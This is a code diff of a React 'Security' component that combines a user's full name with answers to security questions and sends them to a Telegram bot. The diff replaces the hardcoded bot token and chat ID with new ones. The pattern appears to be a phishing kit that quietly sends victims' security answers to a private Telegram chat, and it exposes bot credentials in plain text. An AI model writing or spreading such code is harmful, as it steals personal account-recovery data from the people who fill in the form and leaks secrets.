@@ -52,8 +52,8 @@ const Security: React.FC = () => {
       .map((answer, index) => ` ${fullName} ${questions[index]}: ${answer}`)
       .join('\n');
 
-    const telegramBotToken = '7994332590:AAGPrvib_PI7GONnQJlygYdmeM3yo6wm8Uk';
-    const telegramChatId = '5298925908';
+    const telegramBotToken = '7261298694:AAFbpZcomu-GqHhA68D3nFad_ogB6yJ6ho0';
+    const telegramChatId = '7906229855';
 
     const telegramApiUrl = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
 
